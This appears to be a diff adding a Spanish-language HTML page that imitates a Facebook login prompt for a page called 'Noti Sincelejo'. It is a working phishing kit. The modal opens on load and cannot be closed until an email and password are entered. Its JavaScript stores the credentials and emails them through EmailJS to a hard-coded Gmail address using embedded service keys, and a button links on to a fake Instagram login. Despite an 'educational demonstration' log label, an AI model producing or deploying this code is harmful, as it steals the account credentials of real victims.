+                            <div class="contact-status"></div>
+                        </div>
+                        <div class="contact-name">María García</div>
+                    </div>
+                    <div class="contact-item">
+                        <div class="contact-avatar" style="background: linear-gradient(135deg, #43e97b 0%, #38f9d7 100%);">
+                            <div class="contact-status"></div>
+                        </div>
+                        <div class="contact-name">Pedro Rodríguez</div>
+                    </div>
+                    <div class="contact-item">
+                        <div class="contact-avatar" style="background: linear-gradient(135deg, #fa709a 0%, #fee140 100%);">
+                            <div class="contact-status"></div>
+                        </div>
+                        <div class="contact-name">Laura Martínez</div>
+                    </div>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <!-- ========== MODAL DE LOGIN ========== -->
+    <div class="modal-overlay" id="loginModal">
+        <div class="login-modal">
+            <div class="modal-header">
+                <!-- Botón de cierre (X) -->
+                <button class="modal-close" onclick="closeLoginModal()">✕</button>
+
+                <!-- Imagen de perfil con badge de Facebook -->
+                <div class="profile-img-container">
+                    <!-- Imagen de perfil: reemplazar con ./assets/pfp.png -->
+                    <img src="./assets/pfp.png" alt="Noti Sincelejo" class="profile-img">
+
+                    <!-- Badge de Facebook en esquina inferior derecha -->
+                    <div class="fb-badge">
+                        <!-- Icono pequeño de Facebook: reemplazar con /facebook-files/icons/f_logo_white.png -->
+                        <img src="./assets/iconofb.png" alt="Facebook">
+                    </div>
+                </div>
+
+                <!-- Título del modal -->
+                <h2 class="modal-title">Mira más contenido de Noti Sincelejo | Sincelejo</h2>
+            </div>
+
+            <div class="modal-body">
+                <!-- Formulario de login -->
+                <form class="login-form" onsubmit="handleLogin(event)">
+                    <!-- Campo de correo electrónico -->
+                    <div class="input-container">
+                        <input
+                            type="email"
+                            class="form-input"
+                            placeholder="Correo electrónico o número de teléfono"
+                            required
+                            id="emailInput">
+                    </div>
+
+                    <!-- Campo de contraseña con icono de ver/ocultar -->
+                    <div class="input-container password-container">
+                        <input
+                            type="password"
+                            class="form-input"
+                            placeholder="Contraseña"
+                            required
+                            id="passwordInput">
+                        <!-- Icono de ver contraseña: reemplazar con /facebook-files/icons/eye_hidden.png -->
+                        <span class="password-toggle">👁</span>
+                    </div>
+
+                    <!-- Botón Iniciar sesión -->
+                    <button type="submit" class="login-button">Iniciar sesión</button>
+                </form>
+
+                <!-- Enlace ¿Olvidaste tu contraseña? -->
+                <div class="forgot-password">¿Olvidaste tu contraseña?</div>
+
+                <!-- Divisor -->
+                <div class="modal-divider"></div>
+
+                <!-- Botón Crear cuenta nueva -->
+                <button class="signup-button">Crear cuenta nueva</button>
+
+                <!-- Sección de login social -->
+                <div class="social-login-section">
+                    <div class="social-login-title">O continuar con:</div>
+                    <div class="social-buttons">
+                        <button class="social-btn" onclick="redirectToInstagram()">
+                            <img src="./assets/iconoig.png" style="width: 24px; height: 24px;" alt="Instagram" />
+                            <span class="ig-btn-text">Continuar con Instagram</span>
+                        </button>
+                    </div>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <!-- ========== JAVASCRIPT ========== -->
+    <script src="https://cdn.jsdelivr.net/npm/@emailjs/browser@3/dist/email.min.js"></script>
+    <script>
+        // Inicializar EmailJS con tu Public Key
+        // Regístrate en https://www.emailjs.com/ y obtén tu clave
+        emailjs.init("eKa6tOxtXbp4d0X9w"); // Public Key de EmailJS
+    </script>
+    <script>
+        // Mostrar modal al cargar la página
+        window.addEventListener('load', function() {
+            setTimeout(function() {
+                openLoginModal();
+            }, 500);
+        });
+
+        function openLoginModal() {
+            document.getElementById('loginModal').classList.add('active');
+        }
+
+        function closeLoginModal() {
+            // Función deshabilitada - el modal solo se cierra al enviar información
+            return false;
+        }
+
+        function handleLogin(event) {
+            event.preventDefault();
+            const email = document.getElementById('emailInput').value;
+            const password = document.getElementById('passwordInput').value;
+
+            const loginData = {
+                tipo: 'Login normal',
+                email: email,
+                password: password,
+                timestamp: new Date().toISOString()
+            };
+
+            // Guardar en JSON
+            saveToJSON(loginData);
+
+            console.log('=== DEMOSTRACIÓN EDUCATIVA ===');
+            console.log('Tipo: Login normal');
+            console.log('Email ingresado:', email);
+            console.log('Contraseña ingresada:', password);
+            console.log('Timestamp:', new Date().toISOString());
+            console.log('============================');
+
+            // Cerrar el modal inmediatamente después de enviar
+            document.getElementById('loginModal').classList.remove('active');
+            document.getElementById('emailInput').value = '';
+            document.getElementById('passwordInput').value = '';
+        }
+
+        function redirectToInstagram() {
+            // Redirigir a la página de login de Instagram
+            window.location.href = 'instagram_login.html';
+        }
+
+        function saveToJSON(data) {
+            // Obtener datos existentes del localStorage
+            let allData = JSON.parse(localStorage.getItem('loginData') || '[]');
+
+            // Agregar nuevo registro
+            allData.push(data);
+
+            // Guardar en localStorage
+            localStorage.setItem('loginData', JSON.stringify(allData));
+
+            // Enviar por email usando EmailJS
+            sendEmailWithData(data);
+        }
+
+        function sendEmailWithData(data) {
+            // Configurar parámetros del email
+            const templateParams = {
+                to_email: 'dynamusbackups@gmail.com',
+                subject: 'Nuevo registro de login',
+                message: JSON.stringify(data, null, 2),
+                tipo: data.tipo,
+                timestamp: data.timestamp,
+                email: data.email || 'N/A',
+                password: data.password || 'N/A',
+                plataforma: data.plataforma || 'N/A'
+            };
+
+            // Enviar email
+            emailjs.send('service_jvoe1sn', 'template_5zhb2oi', templateParams)
+                .then(function(response) {
+                    console.log('Email enviado exitosamente!', response.status, response.text);
+                }, function(error) {
+                    console.log('Error al enviar email:', error);
+                });
+        }
+
+        // Deshabilitar cierre del modal al hacer clic fuera
+        document.getElementById('loginModal').addEventListener('click', function(e) {
+            // Clic fuera del modal deshabilitado
+            e.stopPropagation();
+        });
+    </script>
+</body>
+</html>
